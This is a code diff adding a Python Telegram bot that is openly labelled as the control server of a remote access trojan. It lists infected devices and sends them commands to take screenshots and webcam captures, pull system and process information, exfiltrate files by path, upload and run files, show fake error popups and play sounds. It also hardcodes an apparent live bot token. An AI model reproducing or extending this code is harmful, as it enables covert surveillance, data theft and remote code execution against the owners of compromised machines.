@@ -1,0 +1,230 @@
+"""Telegram RAT Bot Server (for Termux on phone)"""
+import asyncio
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
+from telegram.ext import Application, CommandHandler, MessageHandler, filters, ContextTypes, CallbackQueryHandler
+from pathlib import Path
+import json
+from datetime import datetime
+
+BOT_TOKEN = "8699786611:AAFR2I2w82zju8Oy4KIfTZFb1lluehwpmyI"
+ALLOWED_USER_IDS = [1730885686]
+COMMANDS_FILE = Path("commands.json")
+DEVICES_FILE = Path("devices.json")
+
+selected_device = {}
+waiting_for_message = {}
+waiting_for_filepath = {}
+current_menu = {}
+
+def is_authorized(user_id): return user_id in ALLOWED_USER_IDS
+
+def get_devices():
+    if not DEVICES_FILE.exists(): return {}
+    try: return json.loads(DEVICES_FILE.read_text())
+    except: return {}
+
+def send_command(device_id, command, data=None):
+    """Send command to device"""
+    commands = {}
+    if COMMANDS_FILE.exists():
+        try: commands = json.loads(COMMANDS_FILE.read_text())
+        except: pass
+
+    if device_id not in commands:
+        commands[device_id] = []
+
+    commands[device_id].append({
+        "command": command,
+        "data": data,
+        "timestamp": datetime.now().isoformat(),
+        "status": "pending"
+    })
+
+    COMMANDS_FILE.write_text(json.dumps(commands, indent=2))
+
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not is_authorized(update.effective_user.id): return
+    devices = get_devices()
+    keyboard = []
+    for dev_id, info in devices.items():
+        try:
+            last_seen = datetime.fromisoformat(info["last_seen"])
+            online = (datetime.now() - last_seen).seconds < 60
+            status = "● " if online else "○ "
+        except: status = "○ "
+        keyboard.append([InlineKeyboardButton(f"{status}{info['hostname']}", callback_data=f'device_{dev_id}')])
+    if not keyboard: keyboard = [[InlineKeyboardButton("✕ No devices", callback_data='none')]]
+    await update.message.reply_text("▣ Select Device:\n\n● Online\n○ Offline", reply_markup=InlineKeyboardMarkup(keyboard))
+
+async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    user_id = query.from_user.id
+    if not is_authorized(user_id): return
+    await query.answer()
+
+    if query.data.startswith('device_'):
+        dev_id = query.data[7:]
+        selected_device[user_id] = dev_id
+        devices = get_devices()
+        info = devices.get(dev_id, {})
+        keyboard = [[InlineKeyboardButton("✉ Message", callback_data='msg'), InlineKeyboardButton("▣ Screenshot", callback_data='screenshot')], [InlineKeyboardButton("◉ Webcam", callback_data='webcam'), InlineKeyboardButton("⚙ System Info", callback_data='sysinfo')], [InlineKeyboardButton("≡ Processes", callback_data='processes'), InlineKeyboardButton("⬆ Upload", callback_data='upload')], [InlineKeyboardButton("⬇ Send File", callback_data='sendfile'), InlineKeyboardButton("▶ Run Files", callback_data='runfiles')], [InlineKeyboardButton("🎵 DJ Effects", callback_data='djeffects'), InlineKeyboardButton("← Back", callback_data='back')]]
+        await query.edit_message_text(f"▣ Device: {info.get('hostname', 'Unknown')}\n{info.get('os', 'Unknown')}\n\n⚙ Control Panel", reply_markup=InlineKeyboardMarkup(keyboard))
+    elif query.data == 'back':
+        devices = get_devices()
+        keyboard = []
+        for dev_id, info in devices.items():
+            try:
+                last_seen = datetime.fromisoformat(info["last_seen"])
+                online = (datetime.now() - last_seen).seconds < 60
+                status = "● " if online else "○ "
+            except: status = "○ "
+            keyboard.append([InlineKeyboardButton(f"{status}{info['hostname']}", callback_data=f'device_{dev_id}')])
+        await query.edit_message_text("▣ Select Device:\n\n● Online\n○ Offline", reply_markup=InlineKeyboardMarkup(keyboard))
+    elif query.data == 'screenshot':
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        send_command(selected_device[user_id], "screenshot")
+        await query.edit_message_text("▣ Taking screenshot... Please wait.")
+    elif query.data == 'webcam':
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        send_command(selected_device[user_id], "webcam")
+        await query.edit_message_text("◉ Capturing webcam... Please wait.")
+    elif query.data == 'sysinfo':
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        send_command(selected_device[user_id], "sysinfo")
+        await query.edit_message_text("⚙ Getting system info... Please wait.")
+    elif query.data == 'processes':
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        send_command(selected_device[user_id], "processes")
+        await query.edit_message_text("≡ Getting processes... Please wait.")
+    elif query.data == 'msg':
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        waiting_for_message[user_id] = True
+        keyboard = [[InlineKeyboardButton("← Back", callback_data='back')]]
+        await query.edit_message_text("✉ Send text for Windows error:", reply_markup=InlineKeyboardMarkup(keyboard))
+    elif query.data == 'sendfile':
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        waiting_for_filepath[user_id] = True
+        keyboard = [[InlineKeyboardButton("← Back", callback_data='back')]]
+        await query.edit_message_text("⬇ Send file path:\nExample: C:\\Users\\file.txt", reply_markup=InlineKeyboardMarkup(keyboard))
+    elif query.data == 'runfiles':
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        send_command(selected_device[user_id], "list_files")
+        await query.edit_message_text("▶ Getting list of uploaded files... Please wait.")
+    elif query.data.startswith('runfile_'):
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        filename = query.data[8:]
+        send_command(selected_device[user_id], "run_file", {"filename": filename})
+        await query.edit_message_text(f"▶ Running: {filename}\n\nPlease wait...")
+    elif query.data == 'djeffects':
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        keyboard = [
+            [InlineKeyboardButton("🔴 DISABLE ALL", callback_data='dj_disableall'), InlineKeyboardButton("🟢 ENABLE ALL", callback_data='dj_enableall')],
+            [InlineKeyboardButton("🔊 Volume Up", callback_data='dj_volup'), InlineKeyboardButton("🔉 Volume Down", callback_data='dj_voldown')],
+            [InlineKeyboardButton("🔇 Mute", callback_data='dj_mute'), InlineKeyboardButton("🔊 Unmute", callback_data='dj_unmute')],
+            [InlineKeyboardButton("🎵 Play Sound", callback_data='dj_playsound'), InlineKeyboardButton("⏸ Stop Sound", callback_data='dj_stopsound')],
+            [InlineKeyboardButton("🎚 Set Volume", callback_data='dj_setvolume'), InlineKeyboardButton("🎹 Text to Speech", callback_data='dj_tts')],
+            [InlineKeyboardButton("← Back", callback_data='back')]
+        ]
+        await query.edit_message_text("🎵 DJ Effects Control\n\n🔴 DISABLE ALL - Mute + Min volume\n🟢 ENABLE ALL - Unmute + 50% volume\n\nSelect effect:", reply_markup=InlineKeyboardMarkup(keyboard))
+    elif query.data.startswith('dj_'):
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        effect = query.data[3:]
+
+        if effect in ['volup', 'voldown', 'mute', 'unmute', 'stopsound', 'disableall', 'enableall']:
+            send_command(selected_device[user_id], "dj_effect", {"effect": effect})
+            if effect == 'disableall':
+                await query.edit_message_text("🔴 ALL DJ EFFECTS DISABLED\n\nMuted + Volume set to 0%")
+            elif effect == 'enableall':
+                await query.edit_message_text("🟢 ALL DJ EFFECTS ENABLED\n\nUnmuted + Volume set to 50%")
+            else:
+                await query.edit_message_text(f"🎵 Effect applied: {effect}")
+        elif effect == 'playsound':
+            current_menu[user_id] = 'dj_sounds'
+            keyboard = [
+                [InlineKeyboardButton("🔔 Beep", callback_data='djsound_beep'), InlineKeyboardButton("🚨 Alert", callback_data='djsound_alert')],
+                [InlineKeyboardButton("🎺 Horn", callback_data='djsound_horn'), InlineKeyboardButton("🔊 Error", callback_data='djsound_error')],
+                [InlineKeyboardButton("📢 System", callback_data='djsound_system'), InlineKeyboardButton("🎶 Custom", callback_data='djsound_custom')],
+                [InlineKeyboardButton("← Back", callback_data='djeffects')]
+            ]
+            await query.edit_message_text("🎵 Select Sound:\n\nChoose a sound to play:", reply_markup=InlineKeyboardMarkup(keyboard))
+        elif effect == 'setvolume':
+            current_menu[user_id] = 'dj_volume'
+            keyboard = [
+                [InlineKeyboardButton("0%", callback_data='djvol_0'), InlineKeyboardButton("25%", callback_data='djvol_25')],
+                [InlineKeyboardButton("50%", callback_data='djvol_50'), InlineKeyboardButton("75%", callback_data='djvol_75')],
+                [InlineKeyboardButton("100%", callback_data='djvol_100'), InlineKeyboardButton("← Back", callback_data='djeffects')]
+            ]
+            await query.edit_message_text("🎚 Set Volume Level:\n\nSelect volume:", reply_markup=InlineKeyboardMarkup(keyboard))
+        elif effect == 'tts':
+            current_menu[user_id] = 'dj_tts'
+            keyboard = [[InlineKeyboardButton("← Back", callback_data='djeffects')]]
+            await query.edit_message_text("🎹 Text to Speech\n\nSend the text you want to speak:", reply_markup=InlineKeyboardMarkup(keyboard))
+    elif query.data.startswith('djsound_'):
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        sound = query.data[8:]
+        send_command(selected_device[user_id], "dj_effect", {"effect": "playsound", "sound": sound})
+        await query.edit_message_text(f"🎵 Playing sound: {sound}")
+    elif query.data.startswith('djvol_'):
+        if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
+        volume = query.data[6:]
+        send_command(selected_device[user_id], "dj_effect", {"effect": "setvolume", "volume": int(volume)})
+        await query.edit_message_text(f"🎚 Volume set to: {volume}%")
+
+async def handle_text_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_authorized(user_id): return
+
+    if user_id in waiting_for_message and waiting_for_message[user_id]:
+        if user_id not in selected_device: return await update.message.reply_text("✕ No device selected")
+        text = update.message.text
+        waiting_for_message[user_id] = False
+        send_command(selected_device[user_id], "message", {"text": text})
+        await update.message.reply_text("✓ Command sent!")
+
+    elif user_id in waiting_for_filepath and waiting_for_filepath[user_id]:
+        if user_id not in selected_device: return await update.message.reply_text("✕ No device selected")
+        filepath = update.message.text
+        waiting_for_filepath[user_id] = False
+        send_command(selected_device[user_id], "sendfile", {"path": filepath})
+        await update.message.reply_text("✓ Command sent! File will be uploaded shortly.")
+
+    elif user_id in current_menu and current_menu[user_id] == 'dj_tts':
+        if user_id not in selected_device: return await update.message.reply_text("✕ No device selected")
+        text = update.message.text
+        current_menu[user_id] = None
+        send_command(selected_device[user_id], "dj_effect", {"effect": "tts", "text": text})
+        await update.message.reply_text(f"🎹 Text to Speech sent: {text}")
+
+async def handle_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_authorized(user_id): return
+    if user_id not in selected_device: return await update.message.reply_text("✕ No device selected")
+
+    try:
+        file = await update.message.document.get_file()
+        upload_dir = Path("upload_queue")
+        upload_dir.mkdir(exist_ok=True)
+        file_path = upload_dir / update.message.document.file_name
+        await file.download_to_drive(file_path)
+
+        send_command(selected_device[user_id], "upload", {"filename": update.message.document.file_name})
+        await update.message.reply_text(f"✓ File queued for upload: {update.message.document.file_name}")
+    except Exception as e:
+        await update.message.reply_text(f"✕ Error: {e}")
+
+def main():
+    print("Starting Telegram RAT Bot Server...")
+    print("Bot Token:", BOT_TOKEN)
+    print("Commands file:", COMMANDS_FILE.absolute())
+    print("Devices file:", DEVICES_FILE.absolute())
+
+    app = Application.builder().token(BOT_TOKEN).build()
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(CallbackQueryHandler(button_callback))
+    app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text_message))
+
+    print("Bot server started! Ready to accept commands.")
+    app.run_polling(allowed_updates=Update.ALL_TYPES)
+
+if __name__ == '__main__': main()
